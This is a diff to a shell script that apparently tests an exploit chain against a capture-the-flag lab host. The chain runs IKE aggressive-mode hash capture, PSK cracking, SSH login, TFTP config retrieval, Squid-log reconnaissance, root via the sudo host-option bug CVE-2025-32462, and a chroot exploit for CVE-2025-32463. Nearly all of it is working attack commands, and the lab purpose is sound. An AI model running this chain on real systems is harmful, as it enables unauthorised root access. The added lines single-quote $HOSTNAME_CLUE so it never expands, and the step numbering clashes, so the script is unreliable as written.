@@ -11,6 +11,8 @@ SSH_OPTS=(-o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o Preferr
 echo "[1/6] Capture the real IKEv1 Aggressive Mode exchange"
 ike-scan -A --retry=2 --timeout=2000 --pskcrack="$WORK/ike.hash" "$TARGET" | tee "$WORK/ike-scan.txt"
 grep -Fq 'ID(Type=ID_USER_FQDN, Value=ike@expressway.htb)' "$WORK/ike-scan.txt"
+grep -Fq '(XAUTH)' "$WORK/ike-scan.txt"
+grep -Fq '(Dead Peer Detection v1.0)' "$WORK/ike-scan.txt"
 test -s "$WORK/ike.hash"
 
 echo "[2/6] Recover the PSK offline with Hashcat"
@@ -29,19 +31,23 @@ tftp "$TARGET" -c get ciscortr.cfg
 grep -Fq 'crypto isakmp policy 1' ciscortr.cfg
 grep -Fq 'hostname expressway' ciscortr.cfg
 
-echo "[5/6] Verify CVE-2025-32462 with both vulnerable sudo binaries"
+echo "[5/6] Discover the host alias from the inactive Squid access log"
+HOSTNAME_CLUE="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" "grep -o 'offramp\\.expressway\\.htb' /var/log/squid/access.log.1 | head -n 1" 2>/dev/null)"
+test "$HOSTNAME_CLUE" = "offramp.expressway.htb"
+
+echo "[6/7] Verify CVE-2025-32462 with both vulnerable sudo binaries"
 if sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" '/usr/bin/sudo -n /usr/bin/id -u' >/dev/null 2>&1; then
     echo "Unexpected: sudo without a host override succeeded"
     exit 1
 fi
-HOST_UID="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" '/usr/bin/sudo -n -h offramp.expressway.htb /usr/bin/id -u' 2>/dev/null)"
+HOST_UID="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" '/usr/bin/sudo -n -h $HOSTNAME_CLUE /usr/bin/id -u' 2>/dev/null)"
 test "$HOST_UID" = "0"
-LOCAL_HOST_UID="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" '/usr/local/bin/sudo -n -h offramp.expressway.htb /usr/bin/id -u' 2>/dev/null)"
+LOCAL_HOST_UID="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" '/usr/local/bin/sudo -n -h $HOSTNAME_CLUE /usr/bin/id -u' 2>/dev/null)"
 test "$LOCAL_HOST_UID" = "0"
-HOST_ROOT="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" '/usr/bin/sudo -n -h offramp.expressway.htb /bin/cat /root/root.txt' 2>/dev/null)"
+HOST_ROOT="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" '/usr/bin/sudo -n -h $HOSTNAME_CLUE /bin/cat /root/root.txt' 2>/dev/null)"
 test "$HOST_ROOT" = "$EXPECTED_ROOT"
 
-echo "[6/6] Verify CVE-2025-32463 with sudo 1.9.17; 1.9.13p3 must remain unaffected"
+echo "[7/7] Verify CVE-2025-32463 with sudo 1.9.17; 1.9.13p3 must remain unaffected"
 base64 -w0 /tests/chroot-exploit.sh > "$WORK/chroot-exploit.b64"
 sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" \
   "echo '$(cat "$WORK/chroot-exploit.b64")' | base64 -d > /tmp/expressway-chroot-exploit.sh && chmod 0755 /tmp/expressway-chroot-exploit.sh && /bin/bash /tmp/expressway-chroot-exploit.sh" \
